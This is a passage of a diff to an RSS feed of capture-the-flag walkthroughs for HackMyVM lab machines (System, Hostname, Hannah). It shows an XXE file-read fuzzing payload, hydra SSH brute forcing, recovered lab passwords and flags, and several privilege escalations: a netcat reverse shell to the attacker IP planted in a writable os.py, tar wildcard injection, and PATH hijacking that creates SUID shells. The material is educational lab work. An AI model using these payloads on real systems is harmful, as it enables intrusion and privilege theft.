+</span></span></span><span style="display:flex;"><span>-w /opt/wordlists/seclists/Discovery/Web-Content/quickhits.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-d <span style="color:#e6db74">&#39;&lt;?xml version=&#34;1.0&#34; encoding=&#34;UTF-8&#34;?&gt;&lt;!DOCTYPE results [&lt;!ENTITY test SYSTEM &#34;file:///home/david/FUZZ&#34;&gt;]&gt;&lt;details&gt;&lt;email&gt;&amp;test;&lt;/email&gt;&lt;password&gt;pass&lt;/password&gt;&lt;/details&gt;&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>--hh <span style="color:#ae81ff">85</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>http://10.10.10.35/magic.php
+</span></span></code></pre></div><p>The scan revealed several interesting files, including <code>.viminfo</code>.</p>
+<p><img alt="Directory enumeration" loading="lazy" src="/images/hmv/system/fuzz_viminfo.png"></p>
+<p>Inspecting <code>.viminfo</code> revealed that David had previously opened:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/local/etc/mypass.txt
+</span></span></code></pre></div><p><img alt=".viminfo" loading="lazy" src="/images/hmv/system/viminfo.png"></p>
+<p>Reading that file through XXE returned what appeared to be David&rsquo;s password written in leetspeak.</p>
+<p><img alt="Password recovered" loading="lazy" src="/images/hmv/system/david_passwd.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: david
+</span></span><span style="display:flex;"><span>Password: h4ck3rd4v!d
+</span></span></code></pre></div><p>SSH authentication was successful.</p>
+<p><img alt="SSH login" loading="lazy" src="/images/hmv/system/ssh_david.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="david--root">david → root</h3>
+<p>The first step was checking for common privilege escalation vectors.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span><span style="display:flex;"><span>which doas
+</span></span></code></pre></div><p>Neither <code>sudo</code> nor <code>doas</code> was available.</p>
+<p><img alt="No sudo" loading="lazy" src="/images/hmv/system/sudo_doas.png"></p>
+<p>I also checked for Linux capabilities.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>getcap -r / 2&gt;/dev/null
+</span></span></code></pre></div><p>No useful capabilities were found.</p>
+<p><img alt="No capabilities" loading="lazy" src="/images/hmv/system/no_cap.png"></p>
+<p>Finally, I searched for SUID binaries.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -perm -4000 -type f 2&gt;/dev/null
+</span></span></code></pre></div><p>Nothing interesting appeared.</p>
+<p><img alt="No SUID" loading="lazy" src="/images/hmv/system/no_suid.png"></p>
+<hr>
+<h3 id="python-library-hijacking">Python Library Hijacking</h3>
+<p>While enumerating <code>/opt</code>, I discovered an interesting script.</p>
+<p><img alt="Script" loading="lazy" src="/images/hmv/system/opt_scr.png"></p>
+<p>The script imported Python&rsquo;s <code>os</code> module while running with elevated privileges.</p>
+<p>Since it relied on the <code>os</code> module, I checked whether the corresponding <code>os.py</code> file was writable.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -name os.py -ls 2&gt;/dev/null
+</span></span></code></pre></div><p>The <code>os.py</code> module used by the script was writable by all users, making Python library hijacking possible.</p>
+<p><img alt="Writable library" loading="lazy" src="/images/hmv/system/fnd_lib.png"></p>
+<p>Initially, I inserted a payload at the beginning of the file to create a SUID shell and later attempted a reverse shell, but neither executed successfully.</p>
+<p>After appending the payload to the end of the module instead, it executed when the privileged script imported the library.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">nvru</span>():
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">import</span> subprocess
+</span></span><span style="display:flex;"><span>    subprocess<span style="color:#f92672">.</span>run([<span style="color:#e6db74">&#34;nc&#34;</span>,<span style="color:#e6db74">&#34;-e&#34;</span>,<span style="color:#e6db74">&#34;/bin/bash&#34;</span>,<span style="color:#e6db74">&#34;10.10.10.2&#34;</span>,<span style="color:#e6db74">&#34;9001&#34;</span>])
+</span></span><span style="display:flex;"><span>nvru()
+</span></span></code></pre></div><p>Executing the vulnerable script resulted in a SUID-enabled <code>/bin/bash</code>, allowing root access.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/system/root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>david:h4ck3rd4v!d
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:79f3964a3a0f1a050761017111efffe0
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:3aa26937ecfcc6f2ba466c14c89b92c4
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Hostname - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/hostname/</link>
       <pubDate>Tue, 21 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/hostname/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.33&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through information disclosed in the web application, and escalate privileges by abusing a vulnerable tar backup cron job.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/hostname/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.33 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1 Debian 5
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    nginx 1.18.0
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed two services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Hostname machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.33</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through information disclosed in the web application, and escalate privileges by abusing a vulnerable tar backup cron job.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/hostname/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.33 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1 Debian 5
+</span></span><span style="display:flex;"><span>80/tcp open  http    nginx 1.18.0
+</span></span></code></pre></div><p>The scan revealed two services:</p>
+<ul>
+<li>SSH on port <code>22</code></li>
+<li>HTTP (nginx) on port <code>80</code></li>
+</ul>
+<p>The web application was the obvious starting point.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<p>Browsing the website presented a simple page asking for a secret.</p>
+<p><img alt="HTTP page" loading="lazy" src="/images/hmv/hostname/http.png"></p>
+<p>Inspecting the page source revealed two interesting pieces of information:</p>
+<p><img alt="Page source" loading="lazy" src="/images/hmv/hostname/http_src.png"></p>
+<ul>
+<li>Username: <code>po</code></li>
+<li>Base64 string:</li>
+</ul>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>S3VuZ19GdV9QNG5kYQ==
+</span></span></code></pre></div><p><img alt="Source code" loading="lazy" src="/images/hmv/hostname/http_src.png"></p>
+<p>Decoding the Base64 string produced:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Kung_Fu_P4nda
+</span></span></code></pre></div><p><img alt="Decoded value" loading="lazy" src="/images/hmv/hostname/decode.png"></p>
+<p>Since SSH was exposed, I first attempted to authenticate using these values, but the login failed.</p>
+<p><img alt="Failed SSH login" loading="lazy" src="/images/hmv/hostname/no_ssh.png"></p>
+<hr>
+<h3 id="hidden-parameter">Hidden Parameter</h3>
+<p>After reviewing the source code again, I discovered a hidden parameter named <code>secret</code>.</p>
+<p><img alt="Hidden parameter" loading="lazy" src="/images/hmv/hostname/secret_param.png"></p>
+<p>Sending a POST request with the recovered values produced the following JavaScript alert:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s http://10.10.10.33/ <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    -d <span style="color:#e6db74">&#34;secret=Kung_Fu_P4nda&amp;username=po&#34;</span>
+</span></span></code></pre></div><p>Response:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>&lt;<span style="color:#f92672">script</span> <span style="color:#a6e22e">type</span><span style="color:#f92672">=</span><span style="color:#e6db74">&#34;text/javascript&#34;</span>&gt;
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">alert</span>(<span style="color:#e6db74">&#34;!ts-bl4nk&#34;</span>);
+</span></span><span style="display:flex;"><span>&lt;/<span style="color:#f92672">script</span>&gt;
+</span></span></code></pre></div><p><img alt="Alert response" loading="lazy" src="/images/hmv/hostname/alert.png"></p>
+<p>The alert revealed another password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>!ts-bl4nk
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>SSH access was obtained using:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: po
+</span></span><span style="display:flex;"><span>Password: !ts-bl4nk
+</span></span></code></pre></div><p>Using these credentials, I successfully authenticated over SSH.</p>
+<p><img alt="SSH login" loading="lazy" src="/images/hmv/hostname/ssh_po.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="po--oogway">po → oogway</h3>
+<p>The first check was the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/hostname/sudo_perm_po.png"></p>
+<p>The user had no direct sudo permissions.</p>
+<p>While enumerating the system, I checked <code>/etc/sudoers.d/</code> and noticed that the current user could read the configuration files.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ls -l /etc/sudoers.d
+</span></span><span style="display:flex;"><span>cat /etc/sudoers.d/po
+</span></span></code></pre></div><p><img alt="sudoers file" loading="lazy" src="/images/hmv/hostname/sudoers.png"></p>
+<p>The configuration allowed the user <code>po</code> to execute Bash as <code>oogway</code>, provided the hostname was <code>HackMyVm</code>.</p>
+<p>The following command successfully spawned a shell as <code>oogway</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -h HackMyVm -u oogway /bin/bash
+</span></span></code></pre></div><p><img alt="oogway shell" loading="lazy" src="/images/hmv/hostname/su_oogway.png"></p>
+<hr>
+<h3 id="oogway--root">oogway → root</h3>
+<p>As <code>oogway</code>, I checked sudo permissions again, but the account required a password that was not known.</p>
+<p><img alt="sudo permissions" loading="lazy" src="/images/hmv/hostname/sudo_perm_oogway.png"></p>
+<p>During enumeration, I discovered the directory <code>/opt/secret</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ls -la /opt/secret
+</span></span></code></pre></div><p>The directory was empty, but the user had read, write, and execute permissions.</p>
+<p><img alt="Secret directory" loading="lazy" src="/images/hmv/hostname/opt_sec.png"></p>
+<p>This suggested it might be used by an automated process.</p>
+<p>Checking the system cron jobs confirmed that a cron task executed every second and archived the contents of <code>/opt/secret</code> using <code>tar</code> with a wildcard (<code>*</code>).</p>
+<p><img alt="Cron job" loading="lazy" src="/images/hmv/hostname/crontab.png"></p>
+<p>Since the backup used a wildcard, it was vulnerable to the classic GNU tar wildcard injection technique.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://dev.to/devon_argent_f9a11303298a/day-12-auditing-linux-privilege-escalation-vectors-gm3">https://dev.to/devon_argent_f9a11303298a/day-12-auditing-linux-privilege-escalation-vectors-gm3</a></li>
+</ul>
+<p>I placed the required payload files inside <code>/opt/secret</code> to exploit the wildcard injection. When the cron job executed, it copied <code>/bin/bash</code> to <code>/tmp/shell</code> and set the SUID bit on the copied binary.</p>
+<p><img alt="Tar exploitation" loading="lazy" src="/images/hmv/hostname/exp_tar.png"></p>
+<p>After the cron job ran, the SUID binary was successfully created.</p>
+<p><img alt="SUID bash created" loading="lazy" src="/images/hmv/hostname/it_worked.png"></p>
+<p>Executing the SUID binary with the <code>-p</code> option spawned a root shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/tmp/shell -p
+</span></span></code></pre></div><p><img alt="Root " loading="lazy" src="/images/hmv/hostname/shell_p.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Web:
+</span></span><span style="display:flex;"><span>secret=Kung_Fu_P4nda
+</span></span><span style="display:flex;"><span>username=po
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>SSH:
+</span></span><span style="display:flex;"><span>po:!ts-bl4nk
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:081ecc5e6dd6ba0d150fc4bc0e62ec50
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:d5806296126a30ceebeaa172ff9c9151
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Hannah - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/hannah/</link>
       <pubDate>Wed, 15 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/hannah/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.24&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through SSH credential brute forcing, and escalate privileges by abusing an insecure &lt;code&gt;PATH&lt;/code&gt; configuration in a root cron job.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/hannah/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h2 id=&#34;rustscan&#34;&gt;RustScan&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.24 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h2 id=&#34;results&#34;&gt;Results&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT    STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp  open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp  open  http    nginx 1.18.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;113/tcp open  ident
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only three ports were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Hannah machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.24</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through SSH credential brute forcing, and escalate privileges by abusing an insecure <code>PATH</code> configuration in a root cron job.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/hannah/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h2 id="rustscan">RustScan</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.24 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h2 id="results">Results</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT    STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp  open  ssh     OpenSSH 8.4p1 Debian 5+deb11u1
+</span></span><span style="display:flex;"><span>80/tcp  open  http    nginx 1.18.0
+</span></span><span style="display:flex;"><span>113/tcp open  ident
+</span></span></code></pre></div><p>Only three ports were exposed:</p>
+<ul>
+<li><strong>22</strong> - SSH</li>
+<li><strong>80</strong> - HTTP (nginx)</li>
+<li><strong>113</strong> - Ident</li>
+</ul>
+<p>SSH immediately became an interesting target because Nmap revealed the username <strong>moksha</strong> as the owner of the HTTP service.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="http">HTTP</h2>
+<p>Browsing to the web server only displayed a simple <strong>&ldquo;Under construction&rdquo;</strong> page.</p>
+<p>There was nothing useful in the page source.</p>
+<p><img alt="Website" loading="lazy" src="/images/hmv/hannah/http.png"></p>
+<hr>
+<h2 id="robotstxt">robots.txt</h2>
+<p>Checking <code>robots.txt</code> revealed an interesting entry.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/enlightenment
+</span></span></code></pre></div><p><img alt="robots" loading="lazy" src="/images/hmv/hannah/robots.png"></p>
+<p>Unfortunately, visiting the directory only resulted in a <strong>404 Not Found</strong> page.</p>
+<p><img alt="404" loading="lazy" src="/images/hmv/hannah/404.png"></p>
+<p>Since nothing useful was available through the website, I continued with further enumeration.</p>
+<hr>
+<h2 id="directory-enumeration">Directory Enumeration</h2>
+<p>Directory brute forcing did not reveal any additional content.</p>
+<p>Because Nmap had already disclosed the username <strong>moksha</strong>, I decided to attempt password brute forcing against SSH instead.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h2 id="ssh-brute-force">SSH Brute Force</h2>
+<p>Using Hydra:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>hydra -l moksha -P /opt/wordlists/rockyou-75.txt ssh://10.10.10.24
+</span></span></code></pre></div><p>Hydra successfully recovered the credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: moksha
+</span></span><span style="display:flex;"><span>Password: hannah
+</span></span></code></pre></div><p><img alt="Hydra" loading="lazy" src="/images/hmv/hannah/brute.png"></p>
+<p>Using the recovered credentials, SSH authentication succeeded.</p>
+<p><img alt="SSH Login" loading="lazy" src="/images/hmv/hannah/ssh_moksha.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h2 id="enumeration-1">Enumeration</h2>
+<p>The first thing I checked was whether sudo was installed.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>However, <code>sudo</code> was not installed.</p>
+<p><img alt="sudo" loading="lazy" src="/images/hmv/hannah/sudo.png"></p>
+<p>I also checked whether the system used <strong>doas</strong> instead.</p>
+<p>Unfortunately, it was not available either.</p>
+<p><img alt="doas" loading="lazy" src="/images/hmv/hannah/doas_path.png"></p>
+<p>I continued searching for common privilege escalation vectors.</p>
+<h3 id="opt">/opt</h3>
+<p>Nothing interesting was found.</p>
+<p><img alt="opt" loading="lazy" src="/images/hmv/hannah/opt.png"></p>
+<h3 id="web-directory">Web Directory</h3>
+<p>The web directory also contained nothing useful.</p>
+<p><img alt="web" loading="lazy" src="/images/hmv/hannah/web.png"></p>
+<h3 id="user-cron-jobs">User Cron Jobs</h3>
+<p>The <strong>moksha</strong> user had no cron jobs configured.</p>
+<p><img alt="moksha cron" loading="lazy" src="/images/hmv/hannah/moksha_cron.png"></p>
+<hr>
+<h2 id="root-cron-job">Root Cron Job</h2>
+<p>Checking root&rsquo;s cron jobs revealed something much more interesting.</p>
+<p>Root periodically executed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>touch /tmp/enlIghtenment
+</span></span></code></pre></div><p><img alt="Root Cron" loading="lazy" src="/images/hmv/hannah/root_cron.png"></p>
+<p>While inspecting the environment, I noticed that <code>/media</code> was included in the system <code>PATH</code>.</p>
+<p>Even more importantly, <code>/media</code> was <strong>world writable</strong>, allowing any user to create executable files there.</p>
+<p><img alt="Media Permissions" loading="lazy" src="/images/hmv/hannah/media_perm.png"></p>
+<p>This opened the door for a classic <strong>PATH hijacking</strong> attack.</p>
+<hr>
+<h2 id="path-hijacking">PATH Hijacking</h2>
+<p>I created a malicious executable named <code>touch</code> inside <code>/media</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/usr/bin/env bash
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>cp /bin/bash /tmp/shell
+</span></span><span style="display:flex;"><span>chmod u+s /tmp/shell
+</span></span></code></pre></div><p>After creating the file, I made it executable.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">777</span> /media/touch
+</span></span></code></pre></div><blockquote>
+<p>The <code>777</code> permissions are excessive but acceptable for this CTF demonstration.</p>
+</blockquote>
+<p>To monitor the attack, I watched the <code>/tmp</code> directory.</p>
